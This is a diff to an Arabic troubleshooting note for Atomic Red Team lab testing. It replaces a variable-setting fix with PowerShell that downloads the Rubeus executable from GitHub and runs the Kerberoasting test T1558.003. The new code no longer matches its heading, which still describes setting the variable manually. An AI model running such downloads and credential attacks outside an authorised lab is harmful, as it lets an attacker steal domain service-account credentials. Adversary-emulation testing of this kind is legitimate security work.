@@ -7,7 +7,20 @@
 
 **الحل:** تعيين المتغير يدوياً في الجلسة:
 ```powershell
-$env:USERDNSDOMAIN = "spr320.test"
+
+# فرض TLS 1.2 (حل مشكلة فشل التنزيل)
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+# إنشاء المجلد
+New-Item -ItemType Directory -Force -Path "C:\AtomicRedTeam\ExternalPayloads" | Out-Null
+
+# تنزيل Rubeus (استخدام رابط في اختبار Atomic)
+Invoke-WebRequest -Uri "https://github.com/morgansec/Rubeus/raw/de21c6607e9a07182a2d2eea20bb67a22d3fbf95/Rubeus/bin/Debug/Rubeus45.exe" -OutFile "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe" -UseBasicParsing
+
+# التحقق
+Test-Path "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe"
+
+Invoke-AtomicTest T1558.003 -TestNumbers 2 -TimeoutSeconds 300
 ```
 ثم إعادة اختبار Test 5:
 ```powershell
